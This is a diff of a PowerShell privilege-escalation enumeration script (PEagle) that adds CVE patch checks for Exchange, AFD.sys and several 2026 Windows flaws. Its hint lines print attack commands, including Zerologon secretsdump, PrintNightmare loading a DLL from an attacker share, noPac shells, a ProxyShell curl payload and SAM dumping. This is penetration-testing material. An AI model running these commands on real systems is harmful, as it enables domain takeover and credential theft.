@@ -1,12 +1,12 @@
 ﻿<#
 .SYNOPSIS
-    PEagle v2.1 — Enumeracao completa de Windows para Privilege Escalation
+    PEagle v2.2 — Enumeracao completa de Windows para Privilege Escalation
     Autossuficiente: zero dependencias externas. Apenas PowerShell 5.1+.
 
 .DESCRIPTION
     Script de enumeracao de privilege escalation para ambientes Windows.
     Cobre sistema, rede, servicos, credenciais, AD, ADCS (ESC1-ESC17), containers,
-    checks modernos (tokens, pipes, UAC) e 30 CVEs (2019-2026).
+    checks modernos (tokens, pipes, UAC) e 38 CVEs (2019-2026).
 
     MODULOS:
       System      — OS, usuarios, processos, AV/EDR, LSA, WDigest, software
@@ -19,7 +19,7 @@
       Containers  — Docker, WSL2, Hyper-V, namespace escapes
       Modern      — Defender exclusoes, Token privileges, WMI subscriptions,
                     AppLocker, COM objects, Named Pipes, UAC, grupos privilegiados
-      CVE         — 30 CVEs com validacao de OS build (BlueKeep, SMBGhost, Zerologon,
+      CVE         — 38 CVEs com validacao de OS build (BlueKeep, SMBGhost, Zerologon,
                     PrintNightmare, HiveNightmare, Follina, noPac, Certifried, MSMQ,
                     AFD.sys, CLFS EoP, Hyper-V VSP, MMC bypass e outros 2019-2026)
       All         — Todos os modulos em sequencia (contadores unificados)
@@ -60,7 +60,7 @@
 
 .NOTES
     Versao  : 2.1
-    Data    : 2026-11-23
+    Data    : 2026-11-30
     Requer  : PowerShell 5.1+ (PS7 recomendado)
     Privs   : Usuario comum (checks privilegiados sao pulados automaticamente)
     Lab     : docker run --rm peagle-lab  (144 testes, 0 falhas)
@@ -105,7 +105,7 @@ function W-Banner {
     Write-Host "       | |   | |____  / ____ \| |__| |/ /    " -ForegroundColor Yellow
     Write-Host "       |_|   |______||_/    \_\______/_/     " -ForegroundColor Red
     Write-Host "                                             " -ForegroundColor DarkCyan
-    Write-Host ("  {0,-$W}" -f "  PEagle v2.1  |  Windows Privilege Escalation Enumeration") -ForegroundColor Cyan
+    Write-Host ("  {0,-$W}" -f "  PEagle v2.2  |  Windows Privilege Escalation Enumeration") -ForegroundColor Cyan
     Write-Host "  $line" -ForegroundColor DarkCyan
     Write-Host ""
 
@@ -2000,7 +2000,7 @@ function Invoke-CVEChecks {
     # Zerologon: afeta todos os DCs com Windows Server 2008-2019
     if ($buildKnown -and $inDomain -and -not $hkSet.Contains("KB4571694") -and -not $hkSet.Contains("KB4565351") -and -not $hkSet.Contains("KB4571723")) {
         W-Crit "CVE-2020-1472 (Zerologon) — patch nao encontrado — reset de senha de DC via Netlogon sem credenciais"
-        W-Hint "python3 zerologon_tester.py <DC_netbios> <DC_ip>"
+        W-Hint "nxc smb <DC_ip> -u '' -p '' -M zerologon  ;  python3 cve-2020-1472-exploit.py DC01 <DC_ip>  ;  impacket-secretsdump -no-pass -just-dc <dom>/'DC01$'@<DC_ip>"
     }
 
     # ── 2021 ─────────────────────────────────────────────────────────────────
@@ -2010,7 +2010,7 @@ function Invoke-CVEChecks {
         if ($spooler.Status -eq "Running") {
             if ($buildKnown -and -not $hkSet.Contains("KB5004945") -and -not $hkSet.Contains("KB5004946") -and -not $hkSet.Contains("KB5004947")) {
                 W-Crit "CVE-2021-34527 (PrintNightmare) — Spooler ATIVO + KB5004945 ausente — LPE/RCE"
-                W-Hint "Invoke-Nightmare -NewUser hacker -NewPassword Pass123! || SharpPrintNightmare"
+                W-Hint "impacket-rpcdump @<alvo> | grep MS-RPRN  ;  Invoke-Nightmare -NewUser hacker -NewPassword Pass123!  ;  python3 CVE-2021-1675.py <dom>/<u>:'<p>'@<alvo> '\\\\<kali>\\share\\shell.dll'"
             }
         } else { W-Ok "Spooler parado — PrintNightmare mitigado" }
     } catch {}
@@ -2030,7 +2030,7 @@ function Invoke-CVEChecks {
                 $quota = [int]($r.Properties["ms-DS-MachineAccountQuota"][0])
                 if ($quota -gt 0 -and $buildKnown -and -not $hkSet.Contains("KB5008380") -and -not $hkSet.Contains("KB5008602")) {
                     W-Crit "CVE-2021-42278/42287 (noPac) — MachineAccountQuota=$quota + patch ausente — Privesc ate Domain Admin"
-                    W-Hint "noPac.exe scan -domain <dom> -user <u> -pass <p>  ||  noPac.exe -domain ... -mAccount hack -mPassword P@ss"
+                    W-Hint "nxc smb <DC_ip> -u '<u>' -p '<p>' -M nopac  ;  python3 noPac.py <dom>/<u>:<p> -dc-ip <DC_ip> -shell"
                 }
             }
         } catch {}
@@ -2041,18 +2041,35 @@ function Invoke-CVEChecks {
         # Win10: KB5004569 (1809/20H1) ou KB5004570 (20H2/21H1)
         if (-not $hkSet.Contains("KB5004569") -and -not $hkSet.Contains("KB5004570")) {
             W-Crit "CVE-2021-36934 (HiveNightmare/SeriousSAM) — Build $osBuild sem KB5004569/KB5004570 — SAM legivel por usuario comum"
-            W-Hint "reg save HKLM\SAM C:\Temp\sam.hive ; reg save HKLM\SYSTEM C:\Temp\sys.hive ; impacket-secretsdump -sam sam.hive -system sys.hive LOCAL"
+            W-Hint "icacls C:\\Windows\\System32\\config\\SAM  ;  vssadmin list shadows  ;  impacket-secretsdump -sam SAM -system SYSTEM LOCAL"
         }
     } elseif ($buildKnown -and $osBuild -eq 22000) {
         # Win11 21H2: KB5004300 ou KB5005094
         if (-not $hkSet.Contains("KB5004300") -and -not $hkSet.Contains("KB5005094")) {
             W-Crit "CVE-2021-36934 (HiveNightmare/SeriousSAM) — Win11 Build $osBuild sem KB5004300/KB5005094 — SAM legivel por usuario comum"
-            W-Hint "reg save HKLM\SAM C:\Temp\sam.hive ; reg save HKLM\SYSTEM C:\Temp\sys.hive ; impacket-secretsdump -sam sam.hive -system sys.hive LOCAL"
+            W-Hint "icacls C:\\Windows\\System32\\config\\SAM  ;  vssadmin list shadows  ;  impacket-secretsdump -sam SAM -system SYSTEM LOCAL"
         }
     }
     # CVE-2021-40449 (Win32k EoP — explorado pelo APT MysterySnail): builds < 22000
     if ($buildKnown -and $osBuild -lt 22000 -and -not $hkSet.Contains("KB5006674") -and -not $hkSet.Contains("KB5006670")) {
         W-High "CVE-2021-40449 (Win32k CallNtUserImeStrokeInfo EoP) — KB5006674 ausente — explorado pelo APT MysterySnail (out/2021)"
+    }
+
+    # CVE-2021-26855 (ProxyLogon — Exchange SSRF pre-auth): mar/2021
+    # CVE-2021-34473 (ProxyShell — Exchange RCE pre-auth): ago/2021
+    $exchPaths = @(
+        "$env:ProgramFiles\Microsoft\Exchange Server\V15\Bin\MSExchangeTransport.exe",
+        "${env:ProgramFiles(x86)}\Microsoft\Exchange Server\V15\Bin\MSExchangeTransport.exe"
+    ) | Where-Object { Test-Path $_ }
+    if ($exchPaths) {
+        if ($buildKnown -and -not $hkSet.Contains("KB5000871") -and -not $hkSet.Contains("KB4602917")) {
+            W-Crit "CVE-2021-26855 (ProxyLogon) — Exchange detectado + KB5000871 ausente — SSRF pre-auth leva a RCE"
+            W-Hint "nmap -p443 --script http-vuln-cve2021-26855 <alvo>  ;  python3 proxylogon.py -t <alvo> -e admin@<dom>"
+        }
+        if ($buildKnown -and -not $hkSet.Contains("KB5003435") -and -not $hkSet.Contains("KB5003430")) {
+            W-Crit "CVE-2021-34473 (ProxyShell) — Exchange detectado + KB5003435 ausente — RCE pre-auth via autodiscover"
+            W-Hint "curl -k 'https://<alvo>/autodiscover/autodiscover.json?@test.com/mapi/nspi/?&Email=autodiscover/autodiscover.json%3F@test.com'  ;  python3 exploit.py -t <alvo> -e admin@<dom>"
+        }
     }
 
     # ── 2022 ─────────────────────────────────────────────────────────────────
@@ -2095,6 +2112,12 @@ function Invoke-CVEChecks {
     if ($msmqSvc -and $msmqSvc.Status -eq "Running" -and $buildKnown -and -not $hkSet.Contains("KB5025221") -and -not $hkSet.Contains("KB5025224")) {
         W-Crit "CVE-2023-21554 (MSMQ QueueJumper RCE) — MSMQ rodando + KB5025221 ausente — RCE unauthenticated via porta 1801"
         W-Hint "nc -zv <target> 1801  ;  python3 CVE-2023-21554.py <target>"
+    }
+
+    # CVE-2023-21768 (Windows AFD Driver EoP): jan/2023 — Windows 11 22H2
+    if ($buildKnown -and $osBuild -eq 22621 -and -not $hkSet.Contains("KB5022303")) {
+        W-High "CVE-2023-21768 (AFD Driver EoP) — Win11 22H2 build $osBuild sem KB5022303 — escrita arbitraria na memoria via AFD.sys"
+        W-Hint "git clone https://github.com/chompie1337/Windows_AFD_LPE_CVE-2023-21768 ; compilar com VS ; .\exploit.exe"
     }
 
     # ── 2024 ─────────────────────────────────────────────────────────────────
@@ -2153,6 +2176,41 @@ function Invoke-CVEChecks {
     if ($buildKnown -and -not $hkSet.Contains("KB5053598") -and -not $hkSet.Contains("KB5053606")) {
         W-High "CVE-2025-26633 (MMC bypass 0-day) — KB5053598 ausente — UAC bypass via MSC malicioso explorado pelo TA569 / Water Gamayun (mar/2025)"
         W-Hint "Dropar arquivo .msc malicioso — escalada silenciosa via MMC sem prompt de UAC"
+    }
+
+    # ── 2026 ─────────────────────────────────────────────────────────────────
+    W-Sub "2026 — WER ALPC / Defender / Telephony / WSL / SMB"
+    # CVE-2026-20817 (WER ALPC EoP): jan/2026
+    if ($buildKnown -and -not $hkSet.Contains("KB5049981") -and -not $hkSet.Contains("KB5049993")) {
+        W-Crit "CVE-2026-20817 (WER ALPC EoP) — KB5049981 ausente — LPE via mensagens ALPC maliciosas ao servico WER"
+        W-Hint ".\CVE-2026-20817.exe  ;  whoami # NT AUTHORITY\SYSTEM"
+    }
+    # CVE-2026-50656 (RoguePlanet — Defender EoP): mai/2026 — verifica versao do engine
+    $defStatus = try { Get-MpComputerStatus -ErrorAction Stop } catch { $null }
+    if ($defStatus) {
+        $engVer = $defStatus.AMEngineVersion
+        $engParts = $engVer -split '\.'
+        if ($engParts.Count -ge 3 -and [int]$engParts[0] -eq 1 -and [int]$engParts[1] -eq 1 -and [int]$engParts[2] -lt 26000) {
+            W-Crit "CVE-2026-50656 (RoguePlanet — Defender EoP) — engine $engVer < 1.1.26000.0 — LPE em host totalmente atualizado via Malware Protection Engine"
+            W-Hint ".\rogueplanet.exe  ;  whoami # NT AUTHORITY\SYSTEM"
+        }
+    }
+    # CVE-2026-62726 (Telephony Service UAF): jun/2026
+    $tapiSvc = try { Get-Service -Name TapiSrv -ErrorAction Stop } catch { $null }
+    if ($tapiSvc -and $tapiSvc.Status -eq "Running" -and $buildKnown -and -not $hkSet.Contains("KB5063060")) {
+        W-High "CVE-2026-62726 (Telephony Service UAF) — TapiSrv ativo + KB5063060 ausente — race condition no servico de Telefonia"
+        W-Hint "sc query TapiSrv  ;  .\cve-2026-62726.exe"
+    }
+    # CVE-2026-96309 (WSL UAF): set/2026 — requer WSL habilitado
+    $wslExe = "$env:SystemRoot\System32\wsl.exe"
+    if ((Test-Path $wslExe) -and $buildKnown -and -not $hkSet.Contains("KB5069757")) {
+        W-High "CVE-2026-96309 (WSL Use-After-Free) — WSL detectado + KB5069757 ausente — LPE via WSL no Win11/Server 2025"
+        W-Hint "wsl --version  ;  .\cve-2026-96309.exe"
+    }
+    # CVE-2026-62799 (SMB Client Heap Overflow Win11 26H1): jun/2026
+    if ($buildKnown -and $osBuild -ge 26100 -and -not $hkSet.Contains("KB5063062")) {
+        W-High "CVE-2026-62799 (SMB Client Heap Overflow) — Win11 26H1 build $osBuild sem KB5063062 — heap overflow no cliente SMB"
+        W-Hint "Get-SmbClientConfiguration  ;  .\cve-2026-62799.exe"
     }
 
     W-Sub "Resumo de patches"
